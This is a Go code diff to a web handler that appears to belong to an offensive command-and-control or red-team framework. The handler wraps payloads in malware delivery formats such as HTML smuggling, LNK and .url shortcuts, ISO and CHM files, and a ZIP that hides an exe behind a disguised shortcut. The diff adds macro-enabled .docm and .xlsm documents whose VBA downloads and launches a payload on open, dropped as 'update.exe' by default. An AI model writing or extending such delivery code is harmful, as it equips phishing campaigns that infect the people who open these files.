@@ -12,22 +12,28 @@ import (
 
 // handleGenerateDelivery wraps a payload as HTML smuggling, a .url shortcut,
 // a cmd.exe LNK, a minimal ISO 9660 image, a CHM help archive, a ZIP archive
-// holding a ZIP-icon shortcut + the hidden exe, or a white-plus-black sideload zip.
+// holding a ZIP-icon shortcut + the hidden exe, a white-plus-black sideload
+// zip, or a macro-enabled Word/Excel document (.docm/.xlsm) whose VBA project
+// downloads and launches the payload URL on open.
 func (s *Server) handleGenerateDelivery(c *gin.Context) {
 	var req struct {
-		Format   string `json:"format"` // html, url, lnk, iso, iso_lnk, chm, zip
+		Format   string `json:"format"` // html, url, lnk, iso, iso_lnk, chm, zip, docm, xlsm
 		Filename string `json:"filename"`
 		URL      string `json:"url"`
 		Command  string `json:"command"`
 		DataB64  string `json:"data_b64"`
 		LnkName  string `json:"lnk_name"` // shortcut member for format=zip (default Report.zip.lnk)
+		Title    string `json:"title"`    // visible document title for docm/xlsm
 	}
 	if err := c.ShouldBindJSON(&req); err != nil {
 		respondError(c, http.StatusBadRequest, "invalid request")
 		return
 	}
 	format := strings.ToLower(strings.TrimSpace(req.Format))
-	filename := filepath.Base(req.Filename)
+	filename := strings.TrimSpace(req.Filename)
+	if filename != "" {
+		filename = filepath.Base(filename)
+	}
 	// A newline in a filename reaches the HTML download attribute and the ISO directory entry;
 	// keep these fields single-line and free of path separators before any builder sees them.
 	if strings.ContainsAny(filename, "\r\n\x00") || strings.ContainsAny(req.Command, "\x00") {
@@ -125,8 +131,30 @@ func (s *Server) handleGenerateDelivery(c *gin.Context) {
 		out, buildErr = payload.BuildZIPWithLNK(req.LnkName, filename, raw)
 		outName = "Report.zip"
 		mime = "application/zip"
+	case "docm", "word", "word_docm", "macro_docm":
+		if strings.TrimSpace(req.URL) == "" {
+			respondError(c, http.StatusBadRequest, "url is required for docm macro documents")
+			return
+		}
+		if filename == "" {
+			filename = "update.exe"
+		}
+		out, buildErr = payload.BuildMacroDocument("docm", req.URL, filename, req.Title)
+		outName = "document.docm"
+		mime = "application/vnd.ms-word.document.macroEnabled.12"
+	case "xlsm", "excel", "excel_xlsm", "macro_xlsm":
+		if strings.TrimSpace(req.URL) == "" {
+			respondError(c, http.StatusBadRequest, "url is required for xlsm macro documents")
+			return
+		}
+		if filename == "" {
+			filename = "update.exe"
+		}
+		out, buildErr = payload.BuildMacroDocument("xlsm", req.URL, filename, req.Title)
+		outName = "workbook.xlsm"
+		mime = "application/vnd.ms-excel.sheet.macroEnabled.12"
 	default:
-		respondError(c, http.StatusBadRequest, "format must be html, url, lnk, iso, iso_lnk, chm, or zip")
+		respondError(c, http.StatusBadRequest, "format must be html, url, lnk, iso, iso_lnk, chm, zip, docm, or xlsm")
 		return
 	}
 	if buildErr != nil {
